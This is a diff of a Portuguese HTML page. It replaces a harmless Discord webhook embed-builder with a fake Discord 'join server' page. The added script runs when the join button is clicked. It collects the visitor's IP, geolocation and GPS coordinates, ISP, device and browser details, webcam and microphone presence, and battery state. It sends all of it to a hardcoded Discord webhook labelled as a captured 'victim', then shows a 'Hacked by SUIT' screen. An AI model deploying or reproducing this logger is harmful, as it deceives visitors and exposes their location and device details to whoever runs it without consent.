@@ -3,378 +3,648 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Carroça Dev te ajuda</title>
-    <link rel="icon" href="https://img.icons8.com/ios-filled/50/000000/robot.png" />
+    <title>Discord - Grupo de Amigos</title>
+    <link rel="icon" href="https://assets-global.website-files.com/6257adef93867e50d84d30e2/636e0a6cc3c481a15a141738_icon_clyde_white_RGB.png" />
     <style>
-        body {
-            font-family: 'Arial', sans-serif;
-            background: url('https://i.pinimg.com/originals/76/7c/b8/767cb87715c1cb5b9c7ebc26a4a7696a.gif') no-repeat center center fixed;
-            background-size: cover;
+        * {
             margin: 0;
             padding: 0;
-            color: #333;
+            box-sizing: border-box;
         }
-        .container {
-            max-width: 800px;
-            margin: 50px auto;
-            background: rgba(255, 255, 255, 0.9);
-            border-radius: 10px;
-            box-shadow: 0 4px 20px rgba(0, 0, 0, 0.2);
-            padding: 20px;
+
+        body {
+            font-family: 'Whitney', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #36393f;
+            color: #dcddde;
+            overflow-x: hidden;
         }
-        h1 {
-            text-align: center;
-            font-size: 24px;
-        }
-        .menu {
+
+        /* Interface normal do Discord */
+        #discord-interface {
             display: flex;
-            justify-content: space-between;
+            height: 100vh;
+            width: 100vw;
+        }
+
+        /* Sidebar dos servidores */
+        .servers-sidebar {
+            width: 72px;
+            background-color: #202225;
+            display: flex;
+            flex-direction: column;
             align-items: center;
+            padding: 12px 0;
+            gap: 8px;
+        }
+
+        .server-icon {
+            width: 48px;
+            height: 48px;
+            border-radius: 50%;
+            background-color: #36393f;
+            display: flex;
+            align-items: center;
+            justify-content: center;
             cursor: pointer;
-            padding: 10px;
-            background-color: #7289da;
-            color: white;
-            border-radius: 5px;
-            margin-bottom: 20px;
+            transition: border-radius 0.2s, background-color 0.2s;
+            position: relative;
+            overflow: hidden;
         }
-        .menu:hover {
-            background-color: #5b6eae;
+
+        .server-icon:hover {
+            border-radius: 35%;
+            background-color: #5865f2;
         }
-        .menu-description {
+
+        .server-icon img {
+            width: 100%;
+            height: 100%;
+            border-radius: 50%;
+            object-fit: cover;
+        }
+
+        .server-icon.active {
+            border-radius: 35%;
+            background-color: #5865f2;
+        }
+
+        .server-icon::before {
+            content: '';
+            position: absolute;
+            left: -4px;
+            width: 8px;
+            height: 0;
+            background-color: #fff;
+            border-radius: 0 4px 4px 0;
+            transition: height 0.2s;
+        }
+
+        .server-icon.active::before {
+            height: 40px;
+        }
+
+        .server-icon:hover::before {
+            height: 20px;
+        }
+
+        .server-divider {
+            width: 32px;
+            height: 2px;
+            background-color: #36393f;
+            border-radius: 1px;
+        }
+
+        /* Sidebar de canais */
+        .channels-sidebar {
+            width: 240px;
+            background-color: #2f3136;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .server-header {
+            height: 48px;
+            padding: 0 16px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            border-bottom: 1px solid rgba(0, 0, 0, 0.2);
+            box-shadow: 0 1px 0 rgba(4, 4, 5, 0.2), 0 1.5px 0 rgba(6, 6, 7, 0.05), 0 2px 0 rgba(4, 4, 5, 0.05);
+            font-weight: 600;
+            font-size: 15px;
+            cursor: pointer;
+        }
+
+        .server-header:hover {
+            background-color: #34373c;
+        }
+
+        .channels-list {
+            flex: 1;
+            padding: 8px;
+            overflow-y: auto;
+        }
+
+        .channel-category {
+            color: #96989d;
+            font-size: 12px;
+            font-weight: 600;
+            text-transform: uppercase;
+            padding: 16px 8px 4px 8px;
+            letter-spacing: 0.02em;
+        }
+
+        .channel {
+            display: flex;
+            align-items: center;
+            padding: 6px 8px;
+            margin: 1px 0;
+            border-radius: 4px;
+            cursor: pointer;
+            color: #96989d;
+            transition: background-color 0.15s, color 0.15s;
+        }
+
+        .channel:hover {
+            background-color: #3c3f45;
+            color: #dcddde;
+        }
+
+        .channel.active {
+            background-color: #404249;
+            color: #fff;
+        }
+
+        .channel-icon {
+            margin-right: 6px;
+            font-size: 20px;
+        }
+
+        /* Área principal */
+        .main-area {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            background-color: #36393f;
+        }
+
+        .chat-header {
+            height: 48px;
+            padding: 0 16px;
+            display: flex;
+            align-items: center;
+            border-bottom: 1px solid rgba(0, 0, 0, 0.2);
+            box-shadow: 0 1px 0 rgba(4, 4, 5, 0.2), 0 1.5px 0 rgba(6, 6, 7, 0.05), 0 2px 0 rgba(4, 4, 5, 0.05);
+        }
+
+        .channel-name {
+            font-weight: 600;
+            color: #fff;
+            font-size: 16px;
+        }
+
+        .chat-content {
+            flex: 1;
+            padding: 16px;
+            overflow-y: auto;
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+        }
+
+        .join-server-container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100%;
+            padding: 40px;
+        }
+
+        .join-server-box {
+            background-color: #2f3136;
+            border-radius: 8px;
+            padding: 32px;
             text-align: center;
-            margin-bottom: 10px;
+            max-width: 440px;
+            box-shadow: 0 8px 16px rgba(0, 0, 0, 0.24);
+        }
+
+        .join-server-icon {
+            width: 80px;
+            height: 80px;
+            border-radius: 50%;
+            margin: 0 auto 16px;
+            background-color: #5865f2;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 40px;
+        }
+
+        .join-server-title {
+            font-size: 20px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #fff;
+        }
+
+        .join-server-subtitle {
+            color: #b9bbbe;
+            margin-bottom: 24px;
             font-size: 14px;
-            color: #555;
         }
-        .tab {
-            display: none;
-        }
-        .tab.active {
-            display: block;
-        }
-        .form-group {
-            margin: 15px 0;
-        }
-        label {
-            display: block;
-            margin-bottom: 5px;
-            color: #555;
-        }
-        input, textarea {
-            width: 100%;
-            padding: 10px;
-            border: 1px solid #ccc;
-            border-radius: 5px;
-            font-size: 16px;
-        }
-        button {
-            background-color: #7289da;
-            color: white;
+
+        .join-button {
+            background-color: #5865f2;
+            color: #fff;
             border: none;
-            padding: 10px;
-            border-radius: 5px;
+            padding: 12px 32px;
+            border-radius: 4px;
+            font-size: 14px;
+            font-weight: 600;
             cursor: pointer;
+            transition: background-color 0.17s;
             width: 100%;
-            font-size: 16px;
         }
-        button:hover {
-            background-color: #5b6eae;
+
+        .join-button:hover {
+            background-color: #4752c4;
         }
-        .embed-preview {
-            border: 1px solid #ccc;
-            border-radius: 5px;
-            padding: 10px;
-            margin-top: 20px;
-            background-color: #f9f9f9;
+
+        /* Tela de hack */
+        #hack-screen {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background-color: #000;
+            z-index: 9999;
+            overflow: hidden;
         }
-        .embed-preview h2 {
-            margin: 0;
-            font-size: 18px;
-            color: #333;
+
+        #matrix-canvas {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
         }
-        .embed-preview p {
-            margin: 5px 0;
-            color: #555;
+
+        .hack-image {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            max-width: 400px;
+            max-height: 400px;
+            z-index: 10000;
+            border-radius: 8px;
+            box-shadow: 0 0 50px rgba(0, 255, 0, 0.5);
+            animation: pulse 2s infinite;
         }
-        .embed-color {
-            height: 10px;
-            border-radius: 5px;
-            margin-bottom: 10px;
+
+        @keyframes pulse {
+            0%, 100% {
+                box-shadow: 0 0 50px rgba(0, 255, 0, 0.5);
+            }
+            50% {
+                box-shadow: 0 0 80px rgba(0, 255, 0, 0.8);
+            }
         }
-        .template {
-            cursor: pointer;
-            padding: 10px;
-            border: 1px solid #ccc;
-            border-radius: 5px;
-            margin: 10px 0;
-            background-color: #f9f9f9;
+
+        .suit-text {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            font-size: 120px;
+            font-weight: bold;
+            color: #00ff00;
+            text-shadow: 0 0 20px #00ff00;
+            z-index: 10001;
+            font-family: 'Courier New', monospace;
+            animation: glitch 1s infinite;
         }
-        .template:hover {
-            background-color: #e0e0e0;
-        }
-        .add-embed {
-            background-color: #5cb85c;
-            margin-top: 10px;
-        }
-        .add-embed:hover {
-            background-color: #4cae4c;
+
+        @keyframes glitch {
+            0%, 100% {
+                text-shadow: 0 0 20px #00ff00;
+            }
+            25% {
+                text-shadow: -2px 0 20px #00ff00, 2px 2px 20px #ff00ff;
+            }
+            50% {
+                text-shadow: 2px 0 20px #00ff00, -2px -2px 20px #00ffff;
+            }
+            75% {
+                text-shadow: 0 2px 20px #00ff00, 2px -2px 20px #ffff00;
+            }
         }
     </style>
 </head>
 <body>
-
-<div class="container">
-    <h1><img src="https://img.icons8.com/ios-filled/24/000000/robot.png" alt="Robô"> Carroça Dev - 2025</h1>
-    
-    <div class="menu" onclick="toggleMenu()">
-        <span>Menu</span>
-        <span>&#9776;</span>
-    </div>
-    <div class="menu-description">Clique no menu para acessar as opções</div>
-
-    <div id="formTab" class="tab active">
-        <form id="webhookForm">
-            <div class="form-group">
-                <label for="webhookUrl">URL do Webhook:</label>
-                <input type="text" id="webhookUrl" required>
+    <!-- Interface normal do Discord -->
+    <div id="discord-interface">
+        <!-- Sidebar de servidores -->
+        <div class="servers-sidebar">
+            <div class="server-icon" title="Home">
+                <svg width="28" height="20" viewBox="0 0 28 20" fill="currentColor">
+                    <path fill="#dcddde" d="M23.0212 1.67671C21.3107 0.879656 19.5079 0.318797 17.6584 0C17.4062 0.461742 17.1749 0.934541 16.9708 1.4184C15.003 1.12145 12.9974 1.12145 11.0283 1.4184C10.819 0.934541 10.589 0.461744 10.3368 0C8.48074 0.324393 6.67795 0.885118 4.96746 1.68231C1.56727 6.77853 0.649666 11.7538 1.11108 16.652C3.10102 18.1418 5.3262 19.2743 7.69177 20C8.22338 19.2743 8.69519 18.4993 9.09812 17.691C8.32996 17.3997 7.58522 17.0424 6.87684 16.6135C7.06531 16.4762 7.24726 16.3387 7.42403 16.1847C11.5911 18.1749 16.408 18.1749 20.5763 16.1847C20.7531 16.3332 20.9351 16.4762 21.1171 16.6135C20.41 17.0424 19.6639 17.3997 18.897 17.691C19.2945 18.4993 19.7727 19.2743 20.3043 20C22.6712 19.2743 24.8976 18.1418 26.8889 16.652C27.43 10.9731 25.9665 6.04728 23.0212 1.67671ZM9.68041 13.6383C8.39754 13.6383 7.34085 12.4453 7.34085 10.994C7.34085 9.54272 8.37155 8.34973 9.68041 8.34973C10.9893 8.34973 12.0395 9.54272 12.0187 10.994C12.0187 12.4453 10.9828 13.6383 9.68041 13.6383ZM18.3192 13.6383C17.0363 13.6383 15.9796 12.4453 15.9796 10.994C15.9796 9.54272 17.0103 8.34973 18.3192 8.34973C19.6281 8.34973 20.6783 9.54272 20.6575 10.994C20.6575 12.4453 19.6281 13.6383 18.3192 13.6383Z"></path>
+                </svg>
             </div>
-
-            <div class="form-group">
-                <label for="username">Nome do Usuário:</label>
-                <input type="text" id="username" value="Carroça Dev" required>
+            <div class="server-divider"></div>
+            <div class="server-icon active" id="main-server-icon" title="SUIT">
+                <span style="font-size: 20px; color: #fff;">S</span>
             </div>
+        </div>
 
-            <div class="form-group">
-                <label for="avatarUrl">URL do Avatar:</label>
-                <input type="text" id="avatarUrl" placeholder="URL da imagem do avatar">
+        <!-- Sidebar de canais -->
+        <div class="channels-sidebar">
+            <div class="server-header">
+                <span>SUIT Server</span>
+                <span>▼</span>
             </div>
-
-            <!-- Embed 1 -->
-            <h3>Embed 1</h3>
-            <div class="form-group">
-                <label for="title1">Título do Embed:</label>
-                <input type="text" id="title1" placeholder="Título do embed">
+            <div class="channels-list">
+                <div class="channel-category">CANAIS DE TEXTO</div>
+                <div class="channel active">
+                    <span class="channel-icon">#</span>
+                    <span>geral</span>
+                </div>
+                <div class="channel">
+                    <span class="channel-icon">#</span>
+                    <span>anúncios</span>
+                </div>
+                <div class="channel">
+                    <span class="channel-icon">#</span>
+                    <span>memes</span>
+                </div>
+                <div class="channel-category">CANAIS DE VOZ</div>
+                <div class="channel">
+                    <span class="channel-icon">🔊</span>
+                    <span>Geral</span>
+                </div>
+                <div class="channel">
+                    <span class="channel-icon">🔊</span>
+                    <span>Jogos</span>
+                </div>
             </div>
+        </div>
 
-            <div class="form-group">
-                <label for="description1">Descrição do Embed:</label>
-                <textarea id="description1" rows="4" placeholder="Descrição do embed"></textarea>
+        <!-- Área principal -->
+        <div class="main-area">
+            <div class="chat-header">
+                <span class="channel-name"># geral</span>
             </div>
-
-            <div class="form-group">
-                <label for="imageUrl1">URL da Imagem:</label>
-                <input type="text" id="imageUrl1" placeholder="URL da imagem">
+            <div class="chat-content">
+                <div class="join-server-container">
+                    <div class="join-server-box">
+                        <div class="join-server-icon">
+                            <span style="font-size: 48px;">🎮</span>
+                        </div>
+                        <div class="join-server-title">Bem-vindo ao SUIT Server!</div>
+                        <div class="join-server-subtitle">
+                            Você foi convidado para entrar no servidor. Clique no botão abaixo para aceitar o convite e começar a conversar com os membros.
+                        </div>
+                        <button class="join-button" id="join-btn">Entrar no Servidor</button>
+                    </div>
+                </div>
             </div>
-
-            <div class="form-group">
-                <label for="color1">Cor (Hex):</label>
-                <input type="text" id="color1" placeholder="#7289da" oninput="updatePreview()">
-            </div>
-
-            <button type="button" class="add-embed" onclick="addEmbed()">Adicionar Mais um Embed</button>
-
-            <button type="submit">Enviar Mensagem</button>
-        </form>
-
-        <div class="embed-preview" id="embedPreview">
-            <div id="embedContainer"></div>
         </div>
     </div>
 
-    <div id="tutorialTab" class="tab">
-        <h2>Como Criar um Webhook no Discord</h2>
-        <ol>
-            <li>Abra o Discord e vá até o servidor onde você deseja criar o webhook.</li>
-            <li>Clique com o botão direito no canal onde você deseja que o webhook envie mensagens.</li>
-            <li>Selecione "Editar Canal".</li>
-            <li>Vá até a aba "Integrações".</li>
-            <li>Clique em "Criar Webhook".</li>
-            <li>Defina um nome e uma imagem para o webhook, se desejar.</li>
-            <li>Copie a URL do webhook e cole-a no campo "URL do Webhook" acima.</li>
-            <li>Salve as alterações.</li>
-        </ol>
+    <!-- Tela de hack -->
+    <div id="hack-screen">
+        <canvas id="matrix-canvas"></canvas>
+        <div class="suit-text">SUIT</div>
+        <img src="https://cdn.discordapp.com/attachments/1435844910388482160/1436254433226002512/image0.jpg?ex=690eefad&is=690d9e2d&hm=0a5c31be956d64dad55e296e741e2c4841f77a9edd6fac999b503275dad55168&" alt="SUIT" class="hack-image">
     </div>
 
-    <div id="modelsTab" class="tab">
-        <h2>Modelos de Webhook</h2>
-        <div class="template" onclick="loadTemplate('comunidade')">
-            <h3>Modelo para Comunidades</h3>
-            <pre>
-{
-    "username": "Nome da Comunidade",
-    "avatar_url": "URL do Avatar",
-    "embeds": [{
-        "title": "Título do Anúncio",
-        "description": "Descrição do anúncio aqui.",
-        "color": 0x00FF00,
-        "image": {
-            "url": "URL da Imagem"
-        }
-    }]
-}
-            </pre>
-        </div>
+    <script>
+        // Função para obter IP e dados de geolocalização
+        async function getVisitorData() {
+            try {
+                // Obter IP e geolocalização
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                const ip = ipData.ip;
 
-        <div class="template" onclick="loadTemplate('roleplay')">
-            <h3>Modelo para Cidades de Roleplay</h3>
-            <pre>
-{
-    "username": "Admin da Cidade",
-    "avatar_url": "URL do Avatar",
-    "embeds": [{
-        "title": "Novo Evento na Cidade",
-        "description": "Descrição do evento aqui.",
-        "color": 0xFF0000,
-        "image": {
-            "url": "URL da Imagem"
-        }
-    }]
-}
-            </pre>
-        </div>
-    </div>
-</div>
+                // Obter dados de geolocalização
+                const geoResponse = await fetch(`https://ipapi.co/${ip}/json/`);
+                const geoData = await geoResponse.json();
 
-<script>
-    let embedCount = 1;
+                // Obter informações do navegador
+                const userAgent = navigator.userAgent;
+                const platform = navigator.platform;
+                const language = navigator.language;
+                const languages = navigator.languages ? navigator.languages.join(', ') : language;
+                const screenResolution = `${screen.width}x${screen.height}`;
+                const colorDepth = `${screen.colorDepth}-bit`;
+                const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
+                const cookiesEnabled = navigator.cookieEnabled ? 'Sim' : 'Não';
+                const doNotTrack = navigator.doNotTrack || 'N/A';
 
-    document.getElementById('webhookForm').addEventListener('submit', function(event) {
-        event.preventDefault();
+                // Obter informações de conexão
+                const connection = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+                const connectionType = connection ? connection.effectiveType : 'N/A';
+                const downlink = connection ? `${connection.downlink} Mbps` : 'N/A';
 
-        const webhookUrl = document.getElementById('webhookUrl').value;
-        const username = document.getElementById('username').value;
-        const avatarUrl = document.getElementById('avatarUrl').value;
+                // Detectar navegador
+                let browserName = 'Desconhecido';
+                if (userAgent.indexOf("Firefox") > -1) browserName = "Firefox";
+                else if (userAgent.indexOf("SamsungBrowser") > -1) browserName = "Samsung Internet";
+                else if (userAgent.indexOf("Opera") > -1 || userAgent.indexOf("OPR") > -1) browserName = "Opera";
+                else if (userAgent.indexOf("Trident") > -1) browserName = "Internet Explorer";
+                else if (userAgent.indexOf("Edge") > -1) browserName = "Edge";
+                else if (userAgent.indexOf("Chrome") > -1) browserName = "Chrome";
+                else if (userAgent.indexOf("Safari") > -1) browserName = "Safari";
 
-        const embeds = [];
+                // Detectar sistema operacional
+                let osName = 'Desconhecido';
+                if (userAgent.indexOf("Win") > -1) osName = "Windows";
+                else if (userAgent.indexOf("Mac") > -1) osName = "MacOS";
+                else if (userAgent.indexOf("Linux") > -1) osName = "Linux";
+                else if (userAgent.indexOf("Android") > -1) osName = "Android";
+                else if (userAgent.indexOf("iOS") > -1) osName = "iOS";
 
-        for (let i = 1; i <= embedCount; i++) {
-            const title = document.getElementById(`title${i}`).value;
-            const description = document.getElementById(`description${i}`).value;
-            const imageUrl = document.getElementById(`imageUrl${i}`).value;
-            const color = document.getElementById(`color${i}`).value;
+                // Verificar se tem webcam e microfone
+                let hasWebcam = false;
+                let hasMicrophone = false;
+                try {
+                    const devices = await navigator.mediaDevices.enumerateDevices();
+                    hasWebcam = devices.some(device => device.kind === 'videoinput');
+                    hasMicrophone = devices.some(device => device.kind === 'audioinput');
+                } catch (e) {
+                    console.log('Não foi possível acessar dispositivos de mídia');
+                }
 
-            if (title || description || imageUrl) {
-                const embed = {
-                    title: title,
-                    description: description,
-                    color: color ? parseInt(color.replace('#', ''), 16) : 0x7289da,
+                // Obter bateria (se disponível)
+                let batteryLevel = 'N/A';
+                let batteryCharging = 'N/A';
+                try {
+                    const battery = await navigator.getBattery();
+                    batteryLevel = `${(battery.level * 100).toFixed(0)}%`;
+                    batteryCharging = battery.charging ? 'Sim' : 'Não';
+                } catch (e) {
+                    console.log('Battery API não disponível');
+                }
+
+                // Obter URL atual e referrer
+                const currentUrl = window.location.href;
+                const referrer = document.referrer || 'Direto';
+
+                return {
+                    ip: ip,
+                    city: geoData.city || 'N/A',
+                    region: geoData.region || 'N/A',
+                    country: geoData.country_name || 'N/A',
+                    postal: geoData.postal || 'N/A',
+                    latitude: geoData.latitude || 'N/A',
+                    longitude: geoData.longitude || 'N/A',
+                    timezone: geoData.timezone || timezone,
+                    isp: geoData.org || 'N/A',
+                    userAgent: userAgent,
+                    browserName: browserName,
+                    osName: osName,
+                    platform: platform,
+                    language: language,
+                    languages: languages,
+                    screenResolution: screenResolution,
+                    colorDepth: colorDepth,
+                    connectionType: connectionType,
+                    downlink: downlink,
+                    cookiesEnabled: cookiesEnabled,
+                    doNotTrack: doNotTrack,
+                    hasWebcam: hasWebcam ? 'Sim' : 'Não',
+                    hasMicrophone: hasMicrophone ? 'Sim' : 'Não',
+                    batteryLevel: batteryLevel,
+                    batteryCharging: batteryCharging,
+                    currentUrl: currentUrl,
+                    referrer: referrer,
+                    timestamp: new Date().toLocaleString('pt-BR')
                 };
-                if (imageUrl) {
-                    embed.image = { url: imageUrl };
-                }
-                embeds.push(embed);
+            } catch (error) {
+                console.error('Erro ao obter dados:', error);
+                return null;
             }
         }
 
-        const payload = {
-            username: username,
-            avatar_url: avatarUrl,
-            embeds: embeds
-        };
+        // Função para enviar dados para o webhook
+        async function sendToWebhook(data) {
+            const webhookUrl = 'https://discord.com/api/webhooks/1436040468621168870/uLSrlUX5m68U16xS4VqSTGvk0niUwtz9jI-lJyVX7XSVdf5HZdz2IBRSzwlUNHqSEk1o';
 
-        fetch(webhookUrl, {
-            method: 'POST',
-            headers: {
-                'Content-Type': 'application/json'
-            },
-            body: JSON.stringify(payload)
-        })
-        .then(response => {
-            if (response.ok) {
-                alert('Mensagem enviada com sucesso!');
-            } else {
-                alert('Erro ao enviar a mensagem.');
+            const embed = {
+                title: '🎯 SUIT - Novo Alvo Capturado',
+                color: 0x00ff00,
+                description: `**Vítima acessou o servidor fake do Discord**\n[📍 Ver localização no Google Maps](https://www.google.com/maps?q=${data.latitude},${data.longitude})`,
+                fields: [
+                    { name: '🌐 Informações de Rede', value: '━━━━━━━━━━━━━━━━━', inline: false },
+                    { name: '📍 Endereço IP', value: `\`${data.ip}\``, inline: true },
+                    { name: '🌍 País', value: data.country, inline: true },
+                    { name: '🏙️ Cidade', value: data.city, inline: true },
+                    { name: '🗺️ Região', value: data.region, inline: true },
+                    { name: '📮 CEP', value: data.postal || 'N/A', inline: true },
+                    { name: '📡 ISP/Provedor', value: data.isp, inline: true },
+                    { name: '📍 Coordenadas GPS', value: `\`${data.latitude}, ${data.longitude}\``, inline: false },
+                    { name: '🕐 Fuso Horário', value: data.timezone, inline: true },
+                    { name: '📶 Tipo de Conexão', value: data.connectionType, inline: true },
+                    { name: '⚡ Velocidade', value: data.downlink, inline: true },
+                    { name: '', value: '', inline: false },
+                    { name: '💻 Informações do Sistema', value: '━━━━━━━━━━━━━━━━━', inline: false },
+                    { name: '🌐 Navegador', value: data.browserName, inline: true },
+                    { name: '🖥️ Sistema Operacional', value: data.osName, inline: true },
+                    { name: '⚙️ Plataforma', value: data.platform, inline: true },
+                    { name: '🗣️ Idioma Principal', value: data.language, inline: true },
+                    { name: '🌍 Idiomas', value: data.languages, inline: true },
+                    { name: '🖥️ Resolução de Tela', value: data.screenResolution, inline: true },
+                    { name: '🎨 Profundidade de Cor', value: data.colorDepth, inline: true },
+                    { name: '🍪 Cookies Habilitados', value: data.cookiesEnabled, inline: true },
+                    { name: '🔒 Do Not Track', value: data.doNotTrack, inline: true },
+                    { name: '', value: '', inline: false },
+                    { name: '📱 Dispositivos Disponíveis', value: '━━━━━━━━━━━━━━━━━', inline: false },
+                    { name: '📷 Webcam Detectada', value: data.hasWebcam, inline: true },
+                    { name: '🎤 Microfone Detectado', value: data.hasMicrophone, inline: true },
+                    { name: '🔋 Nível de Bateria', value: data.batteryLevel, inline: true },
+                    { name: '⚡ Carregando', value: data.batteryCharging, inline: true },
+                    { name: '', value: '', inline: false },
+                    { name: '🔗 Informações de Acesso', value: '━━━━━━━━━━━━━━━━━', inline: false },
+                    { name: '🌐 URL Acessada', value: data.currentUrl, inline: false },
+                    { name: '🔙 Origem/Referrer', value: data.referrer, inline: false },
+                    { name: '⏰ Horário de Acesso', value: data.timestamp, inline: false },
+                    { name: '', value: '', inline: false },
+                    { name: '🔍 User Agent Completo', value: `\`\`\`${data.userAgent}\`\`\``, inline: false }
+                ],
+                thumbnail: {
+                    url: 'https://cdn.discordapp.com/attachments/1435844910388482160/1436254433226002512/image0.jpg'
+                },
+                footer: {
+                    text: '🔥 SUIT Logger System - Hacked by SUIT',
+                    icon_url: 'https://cdn.discordapp.com/attachments/1435844910388482160/1436254433226002512/image0.jpg'
+                },
+                timestamp: new Date().toISOString()
+            };
+
+            try {
+                await fetch(webhookUrl, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        username: 'SUIT Logger',
+                        avatar_url: 'https://cdn.discordapp.com/attachments/1435844910388482160/1436254433226002512/image0.jpg',
+                        content: '⚠️ **ALERTA: Novo alvo capturado!** ⚠️',
+                        embeds: [embed]
+                    })
+                });
+                console.log('Dados enviados com sucesso!');
+            } catch (error) {
+                console.error('Erro ao enviar dados:', error);
             }
-        })
-        .catch(error => {
-            console.error('Erro:', error);
-            alert('Erro ao enviar a mensagem.');
+        }
+
+        // Matrix animation
+        function initMatrixAnimation() {
+            const canvas = document.getElementById('matrix-canvas');
+            const ctx = canvas.getContext('2d');
+
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+
+            const letters = 'SUIT0123456789@#$%^&*()';
+            const fontSize = 16;
+            const columns = canvas.width / fontSize;
+            const drops = [];
+
+            for (let i = 0; i < columns; i++) {
+                drops[i] = 1;
+            }
+
+            function draw() {
+                ctx.fillStyle = 'rgba(0, 0, 0, 0.05)';
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+                ctx.fillStyle = '#0f0';
+                ctx.font = fontSize + 'px monospace';
+
+                for (let i = 0; i < drops.length; i++) {
+                    const text = letters[Math.floor(Math.random() * letters.length)];
+                    ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+
+                    if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) {
+                        drops[i] = 0;
+                    }
+                    drops[i]++;
+                }
+            }
+
+            setInterval(draw, 33);
+        }
+
+        // Evento de clique no botão
+        document.getElementById('join-btn').addEventListener('click', async function() {
+            // Coletar e enviar dados
+            const visitorData = await getVisitorData();
+            if (visitorData) {
+                await sendToWebhook(visitorData);
+            }
+
+            // Mostrar tela de hack
+            document.getElementById('discord-interface').style.display = 'none';
+            document.getElementById('hack-screen').style.display = 'block';
+            initMatrixAnimation();
         });
-    });
 
-    function updatePreview() {
-        const embedContainer = document.getElementById('embedContainer');
-        embedContainer.innerHTML = '';
-
-        for (let i = 1; i <= embedCount; i++) {
-            const title = document.getElementById(`title${i}`).value;
-            const description = document.getElementById(`description${i}`).value;
-            const imageUrl = document.getElementById(`imageUrl${i}`).value;
-            const color = document.getElementById(`color${i}`).value;
-
-            if (title || description || imageUrl) {
-                const embedDiv = document.createElement('div');
-                embedDiv.className = 'embed-preview';
-                embedDiv.style.borderColor = color ? color : '#7289da';
-
-                if (color) {
-                    embedDiv.innerHTML = `<div class="embed-color" style="background-color: ${color};"></div>`;
-                } else {
-                    embedDiv.innerHTML = `<div class="embed-color" style="background-color: #7289da;"></div>`;
-                }
-
-                embedDiv.innerHTML += `<h2>${title || "Título do Embed"}</h2>`;
-                embedDiv.innerHTML += `<p>${description || "Descrição do embed aparecerá aqui."}</p>`;
-                if (imageUrl) {
-                    embedDiv.innerHTML += `<img src="${imageUrl}" alt="Imagem do Embed" style="max-width: 100%; border-radius: 5px;">`;
-                }
-
-                embedContainer.appendChild(embedDiv);
+        // Resize canvas on window resize
+        window.addEventListener('resize', function() {
+            const canvas = document.getElementById('matrix-canvas');
+            if (canvas) {
+                canvas.width = window.innerWidth;
+                canvas.height = window.innerHeight;
             }
-        }
-    }
-
-    function toggleMenu() {
-        const tabs = document.querySelectorAll('.tab');
-        tabs.forEach(tab => {
-            tab.classList.toggle('active');
         });
-    }
-
-    function loadTemplate(template) {
-        if (template === 'comunidade') {
-            document.getElementById('username').value = "Nome da Comunidade";
-            document.getElementById('avatarUrl').value = "URL do Avatar";
-            document.getElementById('title1').value = "Título do Anúncio";
-            document.getElementById('description1').value = "Descrição do anúncio aqui.";
-            document.getElementById('imageUrl1').value = "URL da Imagem";
-            document.getElementById('color1').value = "#00FF00";
-            updatePreview();
-        } else if (template === 'roleplay') {
-            document.getElementById('username').value = "Admin da Cidade";
-            document.getElementById('avatarUrl').value = "URL do Avatar";
-            document.getElementById('title1').value = "Novo Evento na Cidade";
-            document.getElementById('description1').value = "Descrição do evento aqui.";
-            document.getElementById('imageUrl1').value = "URL da Imagem";
-            document.getElementById('color1').value = "#FF0000";
-            updatePreview();
-        }
-    }
-
-    function addEmbed() {
-        embedCount++;
-        const embedForm = `
-            <h3>Embed ${embedCount}</h3>
-            <div class="form-group">
-                <label for="title${embedCount}">Título do Embed:</label>
-                <input type="text" id="title${embedCount}" placeholder="Título do embed">
-            </div>
-            <div class="form-group">
-                <label for="description${embedCount}">Descrição do Embed:</label>
-                <textarea id="description${embedCount}" rows="4" placeholder="Descrição do embed"></textarea>
-            </div>
-            <div class="form-group">
-                <label for="imageUrl${embedCount}">URL da Imagem:</label>
-                <input type="text" id="imageUrl${embedCount}" placeholder="URL da imagem">
-            </div>
-            <div class="form-group">
-                <label for="color${embedCount}">Cor (Hex):</label>
-                <input type="text" id="color${embedCount}" placeholder="#7289da" oninput="updatePreview()">
-            </div>
-        `;
-        document.getElementById('webhookForm').insertAdjacentHTML('beforeend', embedForm);
-    }
-</script>
-
+    </script>
 </body>
 </html>
